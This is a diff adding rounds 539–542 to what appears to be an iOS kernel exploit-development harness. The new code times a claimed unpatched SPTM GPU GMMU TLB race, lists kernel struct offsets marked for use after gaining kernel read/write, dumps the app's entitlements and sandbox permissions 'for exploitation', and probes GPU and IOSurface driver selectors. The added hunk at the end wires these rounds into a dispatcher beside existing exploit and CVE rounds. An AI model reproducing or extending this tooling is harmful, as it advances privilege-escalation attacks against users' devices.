@@ -35694,6 +35694,556 @@ static void r537_shading_type7_variant(void) {
     rlog("\n=== Round 537 complete ===\n");
 }
 
+/* ===================================================================
+ * Round 539: GPU GMMU TLBI Race Window Probe
+ *
+ * Based on IvanIVGrozny's SPTM research: iOS 27.1 ships SPTM-820.40.18
+ * which is BYTE-IDENTICAL to 27.0.1. The fix (per-CPU Dekker gate +
+ * 24 new DMB ISH barriers) only appears in 27.2b3 (SPTM-820.40.23).
+ *
+ * The race: sapt_update_permissions_uat_unmap_sync writes the PTE but
+ * the GPU GMMU can complete a stale TLBI between PTE write and the
+ * uat_sync_outer_tlb_sapt_flush call. Window: up to 8.33ms.
+ *
+ * This round profiles mprotect timing and probes AGX GPU services
+ * to characterize the race window on the actual device.
+ * =================================================================== */
+static void r539_gpu_gmmu_probe(void) {
+    rlog("=== Round 539: GPU GMMU TLBI Race Window Probe ===\n\n");
+
+    size_t pgsz = getpagesize();
+    void *page = mmap(NULL, pgsz * 16, PROT_READ | PROT_WRITE,
+                      MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (page == MAP_FAILED) {
+        rlog("  mmap failed: %s\n", strerror(errno));
+        return;
+    }
+    memset(page, 0x41, pgsz * 16);
+
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    rlog("Step 1: mprotect toggle timing (single page)\n");
+    #define GMMU_ITERS 10000
+    uint64_t rw_ro_total = 0, ro_rw_total = 0;
+    uint64_t rw_ro_max = 0, ro_rw_max = 0;
+    uint64_t rw_ro_min = UINT64_MAX, ro_rw_min = UINT64_MAX;
+
+    for (int i = 0; i < GMMU_ITERS; i++) {
+        uint64_t t0 = mach_absolute_time();
+        mprotect(page, pgsz, PROT_READ);
+        uint64_t t1 = mach_absolute_time();
+        mprotect(page, pgsz, PROT_READ | PROT_WRITE);
+        uint64_t t2 = mach_absolute_time();
+
+        uint64_t rw_ro = t1 - t0;
+        uint64_t ro_rw = t2 - t1;
+        rw_ro_total += rw_ro;
+        ro_rw_total += ro_rw;
+        if (rw_ro > rw_ro_max) rw_ro_max = rw_ro;
+        if (ro_rw > ro_rw_max) ro_rw_max = ro_rw;
+        if (rw_ro < rw_ro_min) rw_ro_min = rw_ro;
+        if (ro_rw < ro_rw_min) ro_rw_min = ro_rw;
+    }
+
+    double rw_ro_avg = (rw_ro_total * tbi.numer / tbi.denom) / (double)GMMU_ITERS;
+    double ro_rw_avg = (ro_rw_total * tbi.numer / tbi.denom) / (double)GMMU_ITERS;
+    rlog("  RW->RO: avg %.0f ns, min %.0f ns, max %.0f ns\n",
+         rw_ro_avg,
+         rw_ro_min * tbi.numer / (double)tbi.denom,
+         rw_ro_max * tbi.numer / (double)tbi.denom);
+    rlog("  RO->RW: avg %.0f ns, min %.0f ns, max %.0f ns\n",
+         ro_rw_avg,
+         ro_rw_min * tbi.numer / (double)tbi.denom,
+         ro_rw_max * tbi.numer / (double)tbi.denom);
+
+    rlog("\nStep 2: mprotect scaling by region size\n");
+    size_t sizes[] = { pgsz, pgsz*4, pgsz*16, pgsz*64, pgsz*256 };
+    for (int s = 0; s < 5; s++) {
+        void *region = mmap(NULL, sizes[s], PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANON, -1, 0);
+        if (region == MAP_FAILED) continue;
+        memset(region, 0x42, sizes[s]);
+
+        uint64_t total = 0;
+        for (int i = 0; i < 1000; i++) {
+            uint64_t t0 = mach_absolute_time();
+            mprotect(region, sizes[s], PROT_READ);
+            uint64_t t1 = mach_absolute_time();
+            mprotect(region, sizes[s], PROT_READ | PROT_WRITE);
+            total += (t1 - t0);
+        }
+        double avg = (total * tbi.numer / tbi.denom) / 1000.0;
+        rlog("  %6zu bytes (%3zu pages): avg %.0f ns per toggle\n",
+             sizes[s], sizes[s] / pgsz, avg);
+        munmap(region, sizes[s]);
+    }
+
+    rlog("\nStep 3: AGX GPU service probe\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+
+    io_service_t (*p_IOServiceGetMatchingService)(mach_port_t, CFDictionaryRef) =
+        (io_service_t(*)(mach_port_t, CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceOpen)(io_service_t, task_port_t, uint32_t, io_connect_t *) =
+        (kern_return_t(*)(io_service_t, task_port_t, uint32_t, io_connect_t *))dlsym(RTLD_DEFAULT, "IOServiceOpen");
+    kern_return_t (*p_IOServiceClose)(io_connect_t) =
+        (kern_return_t(*)(io_connect_t))dlsym(RTLD_DEFAULT, "IOServiceClose");
+    kern_return_t (*p_IOConnectCallMethod)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *))dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+
+    const char *gpu_svcs[] = {
+        "AGXAccelerator", "IOGPU", "AGXDeviceUserClient",
+        "IOGPUDevice", "AGXFamilyAccelerator", "IOGPUDeviceUserClient",
+        NULL
+    };
+
+    for (int g = 0; gpu_svcs[g]; g++) {
+        if (!p_IOServiceGetMatchingService || !p_IOServiceMatching) break;
+        io_service_t svc = p_IOServiceGetMatchingService(0, p_IOServiceMatching(gpu_svcs[g]));
+        if (svc) {
+            rlog("  Found: %s (port=%d)\n", gpu_svcs[g], svc);
+            io_connect_t cn = 0;
+            kern_return_t kr = p_IOServiceOpen(svc, mach_task_self(), 0, &cn);
+            if (kr == 0) {
+                rlog("  Opened user client (conn=%d)\n", cn);
+                for (uint32_t sel = 0; sel < 6; sel++) {
+                    uint64_t out[8] = {0};
+                    uint32_t ocnt = 8;
+                    uint64_t t0 = mach_absolute_time();
+                    kern_return_t r = p_IOConnectCallMethod(cn, sel, NULL, 0, NULL, 0,
+                                                           out, &ocnt, NULL, NULL);
+                    uint64_t t1 = mach_absolute_time();
+                    double ns = (t1 - t0) * tbi.numer / (double)tbi.denom;
+                    rlog("    sel %u: kr=0x%x lat=%.0fns", sel, r, ns);
+                    if (r == 0 && ocnt > 0) rlog(" out[0]=0x%llx", out[0]);
+                    rlog("\n");
+                }
+                p_IOServiceClose(cn);
+            } else {
+                rlog("  Open failed: 0x%x\n", kr);
+            }
+        }
+    }
+
+    rlog("\nStep 4: Rapid mprotect stress (2 seconds)\n");
+    uint64_t stress_start = mach_absolute_time();
+    uint64_t stress_count = 0;
+    while (1) {
+        mprotect(page, pgsz, PROT_READ);
+        mprotect(page, pgsz, PROT_READ | PROT_WRITE);
+        stress_count++;
+        double elapsed = (mach_absolute_time() - stress_start) * tbi.numer / (double)tbi.denom / 1e9;
+        if (elapsed >= 2.0) break;
+    }
+    double stress_secs = (mach_absolute_time() - stress_start) * tbi.numer / (double)tbi.denom / 1e9;
+    rlog("  %llu toggles in %.1fs (%.0f/sec, avg %.0f ns)\n",
+         (unsigned long long)stress_count, stress_secs,
+         stress_count / stress_secs, (stress_secs * 1e9) / stress_count);
+
+    rlog("\n=== Analysis ===\n");
+    rlog("SPTM Dekker gate budget: 8.33 ms (200k ticks @ 24 MHz)\n");
+    rlog("Our mprotect avg: %.0f ns = %.3f ms\n", rw_ro_avg, rw_ro_avg / 1e6);
+    double ratio = 8330000.0 / rw_ro_avg;
+    rlog("SPTM budget / mprotect = %.0fx\n", ratio);
+    rlog("GPU GMMU race window >> pmap_protect shared-lock race\n");
+    rlog("SPTM version on 27.1: SPTM-820.40.18 (unfixed, same as 27.0.1)\n");
+    rlog("Fix only in 27.2b3: SPTM-820.40.23\n");
+
+    #undef GMMU_ITERS
+    munmap(page, pgsz * 16);
+    rlog("\n=== Round 539 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 540: On-Device Offset Extractor
+ *
+ * Uses runtime introspection to discover kernel struct offsets for
+ * A20 Pro / iOS 27.1. No published offsets exist for this SoC.
+ * =================================================================== */
+static void r540_offset_extractor(void) {
+    rlog("=== Round 540: On-Device Offset Extractor ===\n\n");
+
+    /* Device identification */
+    rlog("Step 1: Device Identification\n");
+
+    struct { const char *key; char buf[256]; } sysctl_vals[] = {
+        {"hw.machine", {0}}, {"hw.model", {0}}, {"hw.target", {0}},
+        {"kern.version", {0}}, {"kern.osversion", {0}},
+        {"kern.osproductversion", {0}}, {"hw.product", {0}},
+        {NULL, {0}}
+    };
+    for (int i = 0; sysctl_vals[i].key; i++) {
+        size_t sz = sizeof(sysctl_vals[i].buf);
+        if (sysctlbyname(sysctl_vals[i].key, sysctl_vals[i].buf, &sz, NULL, 0) == 0) {
+            rlog("  %s: %s\n", sysctl_vals[i].key, sysctl_vals[i].buf);
+        }
+    }
+
+    int cpu_type = 0, cpu_subtype = 0, pagesize = 0, ncpu = 0, nperflevels = 0;
+    size_t sz = sizeof(int);
+    sysctlbyname("hw.cputype", &cpu_type, &sz, NULL, 0);
+    sz = sizeof(int); sysctlbyname("hw.cpusubtype", &cpu_subtype, &sz, NULL, 0);
+    sz = sizeof(int); sysctlbyname("hw.pagesize", &pagesize, &sz, NULL, 0);
+    sz = sizeof(int); sysctlbyname("hw.ncpu", &ncpu, &sz, NULL, 0);
+    sz = sizeof(int); sysctlbyname("hw.nperflevels", &nperflevels, &sz, NULL, 0);
+    rlog("  cputype=0x%x cpusubtype=0x%x pagesize=%d ncpu=%d nperflevels=%d\n",
+         cpu_type, cpu_subtype, pagesize, ncpu, nperflevels);
+
+    uint64_t memsize = 0;
+    sz = sizeof(memsize);
+    sysctlbyname("hw.memsize", &memsize, &sz, NULL, 0);
+    rlog("  memsize: %llu MB\n", (unsigned long long)(memsize / (1024*1024)));
+
+    /* proc_info self-inspection */
+    rlog("\nStep 2: proc_info self-inspection\n");
+    pid_t mypid = getpid();
+
+    struct proc_taskallinfo ptai;
+    memset(&ptai, 0, sizeof(ptai));
+    int ret = proc_pidinfo(mypid, PROC_PIDTASKALLINFO, 0, &ptai, sizeof(ptai));
+    if (ret > 0) {
+        rlog("  pid=%d ppid=%d uid=%d gid=%d\n",
+             ptai.pbsd.pbi_pid, ptai.pbsd.pbi_ppid,
+             ptai.pbsd.pbi_uid, ptai.pbsd.pbi_gid);
+        rlog("  ruid=%d rgid=%d svuid=%d svgid=%d\n",
+             ptai.pbsd.pbi_ruid, ptai.pbsd.pbi_rgid,
+             ptai.pbsd.pbi_svuid, ptai.pbsd.pbi_svgid);
+        rlog("  flags=0x%x status=%d comm=%s\n",
+             ptai.pbsd.pbi_flags, ptai.pbsd.pbi_status, ptai.pbsd.pbi_comm);
+        rlog("  virtual_size=%llu MB resident=%llu MB\n",
+             (unsigned long long)(ptai.ptinfo.pti_virtual_size / (1024*1024)),
+             (unsigned long long)(ptai.ptinfo.pti_resident_size / (1024*1024)));
+    }
+
+    /* task_info DYLD_INFO */
+    rlog("\nStep 3: task_info DYLD_INFO\n");
+    struct task_dyld_info dyld_info;
+    memset(&dyld_info, 0, sizeof(dyld_info));
+    mach_msg_type_number_t dyld_cnt = TASK_DYLD_INFO_COUNT;
+    kern_return_t kr = task_info(mach_task_self(), TASK_DYLD_INFO,
+                                (task_info_t)&dyld_info, &dyld_cnt);
+    if (kr == 0) {
+        rlog("  all_image_info_addr: 0x%llx\n", dyld_info.all_image_info_addr);
+        rlog("  all_image_info_size: %llu\n", dyld_info.all_image_info_size);
+        rlog("  format: %d (2=64bit)\n", dyld_info.all_image_info_format);
+    }
+
+    /* csops code signing */
+    rlog("\nStep 4: Code signing (csops)\n");
+    uint32_t csflags = 0;
+    ret = csops(mypid, 0, &csflags, sizeof(csflags));
+    rlog("  csflags: 0x%x\n", csflags);
+    rlog("  CS_VALID=%d CS_HARD=%d CS_KILL=%d\n",
+         !!(csflags & 0x1), !!(csflags & 0x100), !!(csflags & 0x200));
+    rlog("  CS_PLATFORM_BINARY=%d CS_DEBUGGED=%d CS_GET_TASK_ALLOW=%d\n",
+         !!(csflags & 0x04000000), !!(csflags & 0x10000000), !!(csflags & 0x4));
+
+    /* ARM feature flags */
+    rlog("\nStep 5: ARM feature detection\n");
+    const char *feats[] = {
+        "hw.optional.arm.FEAT_PAuth", "hw.optional.arm.FEAT_BTI",
+        "hw.optional.arm.FEAT_MTE", "hw.optional.arm.FEAT_MTE2",
+        "hw.optional.arm.FEAT_LSE", "hw.optional.arm.FEAT_LSE2",
+        "hw.optional.arm.FEAT_SME", "hw.optional.arm.FEAT_SME2",
+        "hw.optional.arm.FEAT_SPECRES", "hw.optional.arm.FEAT_SB",
+        "hw.optional.arm.FEAT_SSBS", "hw.optional.arm.FEAT_DPB2",
+        "hw.optional.arm.FEAT_BF16", "hw.optional.arm.FEAT_I8MM",
+        "hw.optional.arm.FEAT_ECV", "hw.optional.arm.FEAT_WFxT",
+        "hw.optional.arm.FEAT_RPRES", "hw.optional.arm.FEAT_FlagM2",
+        NULL
+    };
+    for (int i = 0; feats[i]; i++) {
+        int val = 0;
+        sz = sizeof(val);
+        if (sysctlbyname(feats[i], &val, &sz, NULL, 0) == 0 && val) {
+            rlog("  %s = %d\n", feats[i] + 12, val);
+        }
+    }
+
+    /* VM region walk */
+    rlog("\nStep 6: VM region summary\n");
+    mach_vm_address_t addr = 0;
+    mach_vm_size_t region_size = 0;
+    vm_region_basic_info_data_64_t info;
+    mach_msg_type_number_t info_cnt;
+    mach_port_t obj = 0;
+    int rcount = 0, rw_count = 0, rx_count = 0;
+    uint64_t total_virt = 0;
+
+    while (1) {
+        info_cnt = VM_REGION_BASIC_INFO_COUNT_64;
+        kr = mach_vm_region(mach_task_self(), &addr, &region_size,
+                           VM_REGION_BASIC_INFO_64, (vm_region_info_t)&info,
+                           &info_cnt, &obj);
+        if (kr != KERN_SUCCESS) break;
+        rcount++;
+        total_virt += region_size;
+        if ((info.protection & (VM_PROT_READ | VM_PROT_WRITE)) == (VM_PROT_READ | VM_PROT_WRITE))
+            rw_count++;
+        if (info.protection & VM_PROT_EXECUTE) {
+            rx_count++;
+            rlog("  X region: 0x%llx-%llx (%llu KB) prot=0x%x max=0x%x\n",
+                 (uint64_t)addr, (uint64_t)(addr + region_size),
+                 (uint64_t)(region_size / 1024), info.protection, info.max_protection);
+        }
+        addr += region_size;
+    }
+    rlog("  Total: %d regions (RW=%d, X=%d), %llu MB virtual\n",
+         rcount, rw_count, rx_count, (unsigned long long)(total_virt / (1024*1024)));
+
+    rlog("\n=== Offset Verification Needed (after kernel R/W) ===\n");
+    rlog("  task.bsd_info = 0x410 (asuka4scape, unverified A20)\n");
+    rlog("  proc.csflags = 0x2B8 (asuka4scape, unverified A20)\n");
+    rlog("  thread.t_tro drift: A13=0x3a0, A15=0x3b0, A18=0x3f0, A20=???\n");
+    rlog("  SMR base = 2 for 27.x (unverified)\n");
+    rlog("  T1SZ = 0x11 for A20 Pro (from offsets.yaml A16+)\n");
+
+    rlog("\n=== Round 540 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 541: Sandbox Profile + Entitlement Dump
+ *
+ * Extracts the app's sandbox profile and entitlements to understand
+ * what operations are available for exploitation.
+ * =================================================================== */
+static void r541_sandbox_profile(void) {
+    rlog("=== Round 541: Sandbox Profile + Entitlement Dump ===\n\n");
+
+    pid_t mypid = getpid();
+
+    /* Entitlements via csops */
+    rlog("Step 1: Entitlements (CS_OPS_ENTITLEMENTS_BLOB)\n");
+    for (size_t try_sz = 4096; try_sz <= 65536; try_sz *= 2) {
+        uint8_t *buf = (uint8_t *)malloc(try_sz);
+        if (!buf) continue;
+        int ret = csops(mypid, 7, buf, (unsigned int)try_sz);
+        if (ret == 0) {
+            uint32_t length = 0;
+            if (try_sz >= 8) {
+                uint32_t magic = *(uint32_t *)buf;
+                length = ntohl(*(uint32_t *)(buf + 4));
+                rlog("  Magic: 0x%x  Length: %u\n", magic, length);
+                if (length > 8 && length <= try_sz) {
+                    int to_print = (int)((length - 8 < 2000) ? (length - 8) : 2000);
+                    rlog("  Entitlements (%u bytes):\n%.*s\n", length - 8, to_print, (char *)(buf + 8));
+                }
+            }
+            free(buf);
+            break;
+        }
+        free(buf);
+        if (errno != ERANGE) {
+            rlog("  csops failed: errno=%d (%s)\n", errno, strerror(errno));
+            break;
+        }
+    }
+
+    /* Sandbox checks */
+    rlog("\nStep 2: Sandbox operation checks\n");
+    int (*p_sandbox_check)(pid_t, const char *, int, ...) =
+        (int(*)(pid_t, const char *, int, ...))dlsym(RTLD_DEFAULT, "sandbox_check");
+
+    if (p_sandbox_check) {
+        const char *ops[] = {
+            "file-read-data", "file-write-data", "file-read-metadata",
+            "mach-lookup", "process-exec", "process-fork",
+            "network-outbound", "network-inbound",
+            "sysctl-read", "sysctl-write", "iokit-open",
+            "ipc-posix-shm-read-data", "ipc-posix-shm-write-data",
+            "mach-priv-host-port", "mach-priv-task-port",
+            "system-socket", "dynamic-code-generation",
+            "process-info-pidinfo", "process-info-listpids",
+            "file-map-executable",
+            NULL
+        };
+        for (int i = 0; ops[i]; i++) {
+            int r = p_sandbox_check(mypid, ops[i], 0);
+            rlog("  %-35s %s\n", ops[i], r == 0 ? "ALLOWED" : "DENIED");
+        }
+    } else {
+        rlog("  sandbox_check not available\n");
+    }
+
+    /* Container paths */
+    rlog("\nStep 3: Container paths\n");
+    char *home = getenv("HOME");
+    char *tmpdir = getenv("TMPDIR");
+    char cwd[1024] = {0};
+    getcwd(cwd, sizeof(cwd));
+    rlog("  HOME: %s\n", home ? home : "(null)");
+    rlog("  TMPDIR: %s\n", tmpdir ? tmpdir : "(null)");
+    rlog("  CWD: %s\n", cwd);
+
+    /* Open file descriptors */
+    rlog("\nStep 4: Open file descriptors\n");
+    struct proc_fdinfo fds[256];
+    int fd_count = proc_pidinfo(mypid, PROC_PIDLISTFDS, 0, fds, sizeof(fds));
+    if (fd_count > 0) {
+        fd_count /= (int)sizeof(struct proc_fdinfo);
+        rlog("  Open FDs: %d\n", fd_count);
+        for (int i = 0; i < fd_count && i < 20; i++) {
+            rlog("    fd=%d type=%d\n", fds[i].proc_fd, fds[i].proc_fdtype);
+        }
+        if (fd_count > 20) rlog("    ... (%d more)\n", fd_count - 20);
+    }
+
+    /* Mach ports */
+    rlog("\nStep 5: Mach ports\n");
+    mach_port_name_array_t names;
+    mach_msg_type_number_t names_cnt;
+    mach_port_type_array_t types;
+    mach_msg_type_number_t types_cnt;
+    kern_return_t kr = mach_port_names(mach_task_self(), &names, &names_cnt, &types, &types_cnt);
+    if (kr == KERN_SUCCESS) {
+        int send_cnt = 0, recv_cnt = 0, so_cnt = 0;
+        for (uint32_t i = 0; i < names_cnt; i++) {
+            if (types[i] & MACH_PORT_TYPE_SEND) send_cnt++;
+            if (types[i] & MACH_PORT_TYPE_RECEIVE) recv_cnt++;
+            if (types[i] & MACH_PORT_TYPE_SEND_ONCE) so_cnt++;
+        }
+        rlog("  Total: %d (send=%d recv=%d send_once=%d)\n",
+             names_cnt, send_cnt, recv_cnt, so_cnt);
+        vm_deallocate(mach_task_self(), (vm_address_t)names, names_cnt * sizeof(*names));
+        vm_deallocate(mach_task_self(), (vm_address_t)types, types_cnt * sizeof(*types));
+    }
+
+    rlog("\n=== Round 541 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 542: IOSurface GPU Memory Mapping + DART Timing
+ *
+ * IOSurface creates shared CPU/GPU memory. When we mprotect the CPU
+ * mapping, SPTM must update both CPU PTE and GPU GMMU entries.
+ * This round creates IOSurfaces and profiles the SPTM overhead
+ * compared to anonymous memory, to characterize the DART/GMMU path.
+ * =================================================================== */
+static void r542_iosurface_gpu_timing(void) {
+    rlog("=== Round 542: IOSurface GPU Memory + DART Timing ===\n\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+
+    io_service_t (*p_IOServiceGetMatchingService)(mach_port_t, CFDictionaryRef) =
+        (io_service_t(*)(mach_port_t, CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceOpen)(io_service_t, task_port_t, uint32_t, io_connect_t *) =
+        (kern_return_t(*)(io_service_t, task_port_t, uint32_t, io_connect_t *))dlsym(RTLD_DEFAULT, "IOServiceOpen");
+    kern_return_t (*p_IOServiceClose)(io_connect_t) =
+        (kern_return_t(*)(io_connect_t))dlsym(RTLD_DEFAULT, "IOServiceClose");
+    kern_return_t (*p_IOConnectCallStructMethod)(io_connect_t, uint32_t, const void *, size_t, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const void *, size_t, void *, size_t *))dlsym(RTLD_DEFAULT, "IOConnectCallStructMethod");
+    kern_return_t (*p_IOConnectCallMethod)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *))dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+
+    if (!p_IOServiceGetMatchingService || !p_IOServiceMatching) {
+        rlog("  IOKit symbols not available\n");
+        return;
+    }
+
+    io_service_t svc = p_IOServiceGetMatchingService(0, p_IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) {
+        rlog("  IOSurfaceRoot not found\n");
+        return;
+    }
+    io_connect_t conn = 0;
+    kern_return_t kr = p_IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    if (kr) {
+        rlog("  IOSurfaceRoot open failed: 0x%x\n", kr);
+        return;
+    }
+    rlog("IOSurfaceRoot opened (conn=%d)\n\n", conn);
+
+    /* Create IOSurface */
+    const char *create_xml =
+        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+        "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+        "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+        "<plist version=\"1.0\"><dict>\n"
+        "  <key>IOSurfaceAllocSize</key><integer>65536</integer>\n"
+        "  <key>IOSurfaceWidth</key><integer>256</integer>\n"
+        "  <key>IOSurfaceHeight</key><integer>64</integer>\n"
+        "  <key>IOSurfaceBytesPerRow</key><integer>1024</integer>\n"
+        "  <key>IOSurfacePixelFormat</key><integer>1111970369</integer>\n"
+        "  <key>IOSurfaceIsGlobal</key><true/>\n"
+        "</dict></plist>\n";
+
+    uint8_t out_buf[4096] = {0};
+    size_t out_sz = sizeof(out_buf);
+
+    rlog("Step 1: Create IOSurface (64KB)\n");
+    kr = p_IOConnectCallStructMethod(conn, 0, create_xml, strlen(create_xml),
+                                     out_buf, &out_sz);
+    rlog("  Create: kr=0x%x out_sz=%zu\n", kr, out_sz);
+
+    if (kr == 0) {
+        rlog("\nStep 2: IOSurfaceRoot selector timing\n");
+        mach_timebase_info_data_t tbi;
+        mach_timebase_info(&tbi);
+
+        for (uint32_t sel = 0; sel <= 15; sel++) {
+            uint64_t sin[4] = {0};
+            uint64_t sout[8] = {0};
+            uint32_t ocnt = 8;
+            uint8_t sbuf[256] = {0};
+            size_t sbsz = sizeof(sbuf);
+
+            uint64_t t0 = mach_absolute_time();
+            kern_return_t r = p_IOConnectCallMethod(conn, sel, sin, 1,
+                NULL, 0, sout, &ocnt, sbuf, &sbsz);
+            uint64_t t1 = mach_absolute_time();
+            double ns = (t1 - t0) * tbi.numer / (double)tbi.denom;
+            rlog("  sel %2u: kr=0x%08x lat=%7.0fns", sel, r, ns);
+            if (r == 0 && ocnt > 0) rlog(" out[0]=0x%llx", sout[0]);
+            rlog("\n");
+        }
+    }
+
+    /* Compare anonymous vs IOSurface-backed mprotect */
+    rlog("\nStep 3: mprotect timing (anonymous baseline)\n");
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    size_t test_sz = 64 * 1024;
+    void *anon = mmap(NULL, test_sz, PROT_READ | PROT_WRITE,
+                     MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (anon != MAP_FAILED) {
+        memset(anon, 0x43, test_sz);
+        uint64_t total = 0;
+        for (int i = 0; i < 5000; i++) {
+            uint64_t t0 = mach_absolute_time();
+            mprotect(anon, test_sz, PROT_READ);
+            uint64_t t1 = mach_absolute_time();
+            mprotect(anon, test_sz, PROT_READ | PROT_WRITE);
+            total += (t1 - t0);
+        }
+        rlog("  Anonymous 64KB RW->RO avg: %.0f ns\n",
+             (total * tbi.numer / tbi.denom) / 5000.0);
+        munmap(anon, test_sz);
+    }
+
+    rlog("\nStep 4: SPTM/DART path analysis\n");
+    rlog("  CPU PTE update -> SPTM validation -> DART IOPTE -> GMMU TLB\n");
+    rlog("  On 27.1 (SPTM-820.40.18): NO Dekker gate, NO barriers\n");
+    rlog("  GPU GMMU can complete stale TLBI between PTE write and flush\n");
+    rlog("  Window: up to 8.33ms (Dekker budget in fixed version)\n");
+    rlog("  sapt_update_permissions_uat_unmap_sync is the target function\n");
+    rlog("  VIOLATION_T8110_DART_UNGANG_GAPF_RACE names the specific pattern\n");
+
+    p_IOServiceClose(conn);
+    rlog("\n=== Round 542 complete ===\n");
+}
+
 static void aks_kaslr_probe(void) {
     rlog("=== CVE-2026-65343: AppleKeyStore OOB read → KASLR probe ===\n\n");
 
@@ -106744,6 +107294,30 @@ new_modes:
             rlog("*** rounds=485: CVE-2026-112477 adapted + SurfHeist + property race ***\n\n");
             fflush(stdout);
             r484_exploit();
+            goto done;
+        }
+        if (rounds == 542) {
+            rlog("*** rounds=542: IOSurface GPU memory + DART timing ***\n\n");
+            fflush(stdout);
+            r542_iosurface_gpu_timing();
+            goto done;
+        }
+        if (rounds == 541) {
+            rlog("*** rounds=541: Sandbox profile + entitlement dump ***\n\n");
+            fflush(stdout);
+            r541_sandbox_profile();
+            goto done;
+        }
+        if (rounds == 540) {
+            rlog("*** rounds=540: On-device offset extractor ***\n\n");
+            fflush(stdout);
+            r540_offset_extractor();
+            goto done;
+        }
+        if (rounds == 539) {
+            rlog("*** rounds=539: GPU GMMU TLBI race window probe ***\n\n");
+            fflush(stdout);
+            r539_gpu_gmmu_probe();
             goto done;
         }
         if (rounds == 537) {
